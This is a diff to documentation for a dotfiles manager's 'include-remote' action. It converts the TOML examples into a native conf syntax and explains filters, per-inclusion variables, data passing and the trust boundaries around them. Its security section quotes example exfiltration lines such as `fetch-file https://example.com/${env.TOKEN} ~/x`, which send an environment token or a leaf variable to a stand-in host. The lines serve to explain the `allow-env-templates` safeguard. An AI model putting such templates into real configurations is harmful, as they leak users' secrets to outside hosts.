@@ -3,13 +3,9 @@
 Takes the actions another repository declares into this one, at this position in
 the list.
 
-```toml
-[[actions]]
-type = "include-remote"
-id = "corp"
-remote = "corporate"
-install-groups = ["shell"]
-exclude-actions = ["p10k"]
+```conf
+[actions]
+corp: include-remote corporate install-groups=[shell] exclude-actions=[p10k]
 ```
 
 | Field             | Type                  | Required | Description                                             |
@@ -19,8 +15,8 @@ exclude-actions = ["p10k"]
 | `install-groups`  | ID or list of IDs     |    no    | Take only the actions naming these groups.              |
 | `exclude-actions` | ID or list of IDs     |    no    | Leave out the actions named.                            |
 | `exclude-groups`  | ID or list of IDs     |    no    | Leave out the actions naming these groups.              |
-| `vars`            | map of name to string |    no    | [Values](#variables-for-one-inclusion) for what it takes. |
-| `data`            | table                 |    no    | [Data](#data-for-one-inclusion) for what it takes.      |
+| `vars`            | string for each name  |    no    | `vars.NAME=value`: [values](#variables-for-one-inclusion) for what it takes. |
+| `data`            | TOML value for each key |  no    | `data.KEY=value`: [data](#data-for-one-inclusion) for what it takes. |
 | `pass-data`       | list of keys          |    no    | Leaf [data](#data-for-one-inclusion) to hand it.        |
 
 `remote` must name a Git remote in the same manifest; undeclared, file, or
@@ -29,10 +25,9 @@ materialization.
 
 The inclusion reads the [manifest](../repoformat.md#repository-layout) in
 `remotes/<remote>/` and splices its actions into this position, in their
-declaration order. Either repository can be in either format. Included
-repository paths, including clone-list sources, resolve from that
-materialization. A present materialization with no manifest fails, as does one
-with both. Expansion finishes before action execution; a malformed included
+declaration order. Included repository paths, including clone-list sources,
+resolve from that materialization. A present materialization with no manifest
+fails. Expansion finishes before action execution; a malformed included
 manifest therefore prevents installation. An absent materialization follows
 [plan completeness](../cmdline.md#plan-completeness).
 
@@ -64,9 +59,8 @@ The inclusion's name also identifies filter warnings and
 
 ## Selecting part of a remote
 
-Filter values are unqualified IDs from the included manifest, as one string
-or a list. With no filters, take all actions. An omitted allow-list differs
-from an empty one: `install-actions = []` takes nothing.
+Filter values are unqualified IDs from the included manifest, one or a list. With no filters, take all actions. An omitted allow-list differs
+from an empty one: `install-actions=[]` takes nothing.
 
 At most one of `install-actions`, `install-groups`, and `exclude-groups` may be
 present. `exclude-actions` may stand alone or accompany either group filter,
@@ -82,12 +76,9 @@ selected records. See [selection](../cmdline.md#selection-by-command).
 
 ## Variables for one inclusion
 
-```toml
-[[actions]]
-type = "include-remote"
-id = "corp"
-remote = "corporate"
-vars = { profile = "work" }
+```conf
+[actions]
+corp: include-remote corporate vars.profile=work
 ```
 
 `vars` maps [variable names](../repoformat.md#names-and-ids) to strings, validated at load time.
@@ -99,12 +90,9 @@ Each value is a [template](../variables.md#templates), evaluated once when the
 inclusion opens, in the **leaf's** scope, so it reads the leaf's variables and
 may read `env`. Reading a variable of the same name extends the leaf's value:
 
-```toml
-[[actions]]
-type = "include-remote"
-id = "corp"
-remote = "corporate"
-vars = { profile = "${profile}-corp" }
+```conf
+[actions]
+corp: include-remote corporate vars.profile=${profile}-corp
 ```
 
 An override cannot read the included remote's own `[vars]`. One that cannot be
@@ -113,8 +101,8 @@ inclusion's scope; a value that does not parse is a load error.
 
 An override changes what the remote's `[vars]` and contributed records read,
 not the leaf's other variables: the leaf works those out once, and the inclusion
-keeps them. With leaf `email = "me@${profile}"` and `profile = "personal"`,
-overriding `profile = "work"` leaves `email` as `me@personal` in the inclusion.
+keeps them. With leaf `email: me@${profile}` and `profile: personal`, overriding
+`profile` with `work` leaves `email` as `me@personal` in the inclusion.
 Override `email` too to change it there.
 
 ## Data for one inclusion
@@ -123,18 +111,14 @@ An inclusion reads its own manifest's [`[data]`](../variables.md#data). The leaf
 can replace whole top-level keys of it, with values written here and with values
 of its own:
 
-```toml
-[[actions]]
-type = "include-remote"
-id = "corp"
-remote = "corporate"
-pass-data = ["models"]
-
-[actions.data]
-packages = ["git", "curl", "jq"]
+```conf
+[actions]
+corp: include-remote corporate pass-data=[models] data.packages=["git", "curl", "jq"]
 ```
 
-`data` holds literal values, under the [rules for `[data]`](../variables.md#data).
+`data` holds literal TOML values, under the
+[rules for `[data]`](../variables.md#data). A key with a dot in it needs quotes:
+`data."a.b"=1` writes one key, and `data.a.b=1` a table with one entry.
 `pass-data` names top-level keys of the leaf's data, each handed over under the
 same name with the value the leaf reads, this machine's
 [`data.toml`](../state.md#datatoml-machine-local-data) included. A name is one exact
@@ -147,7 +131,7 @@ inclusion that stays closed looks nothing up.
 The inclusion sees no other leaf data; see
 [data precedence](../environment.md#data-precedence). It does see the leaf's
 [variables](#variables-for-one-inclusion), so a leaf
-`token_path = "${data.private['path']}"` hands that text to every inclusion,
+`token_path: ${data.private['path']}` hands that text to every inclusion,
 whatever `pass-data` names. A remote can
 [send what it reads](#templates-and-the-host-environment) to a host it chooses,
 so keep such values out of leaf variables an untrusted remote can see.
@@ -183,15 +167,13 @@ Use `-vv` to inspect [inclusion variable blocks](../commands/vars.md#vars-list).
 
 A [template](../variables.md#templates) in a contributed record could send a
 host secret to a URL of the remote author's choosing, as in
-`source = "https://example.com/${env.TOKEN}"`. So it reads
+`fetch-file https://example.com/${env.TOKEN} ~/x`. So it reads
 [`env`](../environment.md#host-environment) only if the leaf sets
 [`allow-env-templates`](../remotes.md#git) on the remote:
 
-```toml
-[remotes.corporate]
-type = "git"
-url = "git@git.example.com:it/dotfiles.git"
-allow-env-templates = true
+```conf
+[remotes]
+corporate: git git@git.example.com:it/dotfiles.git allow-env-templates=true
 ```
 
 Without it, a lookup in `env` fails the record, in a [template
@@ -199,7 +181,7 @@ file](../variables.md#template-files) or an
 [`edit-config`](edit-config.md#assignments) expression or template as in a field. The remote's `[vars]`
 values are templates under the same permission: without it, one reading `env`
 has [no value](../variables.md#variables-with-no-value), so that `${x}` in a URL
-cannot carry what `x = "${env.TOKEN}"` read. A dynamic declaration's
+cannot carry what `x: ${env.TOKEN}` read. A dynamic declaration's
 [fields](../variables.md#templated-fields) are templates too: without the
 permission, a `command` reading `env` leaves the variable with no value, and
 nothing runs, with no warning until something reads it by its bare name; a field
@@ -208,7 +190,7 @@ that reads no `env` works either way.
 A remote's templates can read every leaf value its inclusion keeps, and a
 download needs no permission, so a remote can write a visible leaf variable
 into a URL one of its records fetches and send its value to a host the remote
-chooses, as in `source = "https://example.com/${email}"`. That includes a
+chooses, as in `fetch-file https://example.com/${email} ~/x`. That includes a
 leaf variable built from `env`: the permission guards what the remote's own
 templates read from `env`, not what the leaf already read. Keep secrets out of
 leaf variables an untrusted remote can see, or out of the leaf altogether.
@@ -224,16 +206,14 @@ Leaf templates need no permission either. A leaf `[vars]` value reads
 `env` in the leaf scope, and every inclusion keeps the result, so a leaf
 variable that reads `env` hands that value to every remote. A remote cannot
 steer that value: its `[vars]` never feed a leaf value, so with leaf
-`url = "https://${host}/?t=${env.TOKEN}"` and no leaf `host`, a remote that
+`url: https://${host}/?t=${env.TOKEN}` and no leaf `host`, a remote that
 declares `host` does not choose where the token goes; `url` has no value. To give one inclusion one environment value without
 `allow-env-templates`, pass it through that inclusion's `vars`, which are
 evaluated in the leaf's scope:
 
-```toml
-[[actions]]
-type = "include-remote"
-remote = "corporate"
-vars = { proxy = "${env.HTTPS_PROXY}" }
+```conf
+[actions]
+include-remote corporate vars.proxy=${env.HTTPS_PROXY}
 ```
 
 The permission applies only to a checkout of the repository
@@ -255,8 +235,7 @@ begins with. An included action cannot follow a remote.
 ## What an included action may not write
 
 Included repository paths must refer to the declaring repository's own tree.
-Remote references (`@core/files/zshrc` or the structured equivalent) are
-refused even if that manifest declares the remote.
+Remote references, such as `@core/files/zshrc`, are refused even if that manifest declares the remote.
 
 Nested `include-remote` records instead warn and are dropped; other actions
 are contributed normally. The nested remote need not exist, since it will
@@ -273,11 +252,9 @@ fail. Value validation is skipped: invalid URLs, digests, templates,
 conditions, empty refs, and case-colliding remote keys do not fail a run that
 includes the manifest.
 
-The two formats differ in what counts as shape. The native format checks the
-syntax of every `${...}` as it reads the file, so an unclosed or malformed one in
-an ignored remote fails the load in `batfiles.conf`, at its place in the file,
-and is ignored in `batfiles.toml`. An interpolation that is well formed is not
-evaluated in either.
+Syntax still counts: an unclosed or malformed `${...}` in an ignored remote
+fails the load, at its place in the file. One that is well formed is not
+evaluated.
 
 Nothing materializes these remotes or allows an included action to source them.
 
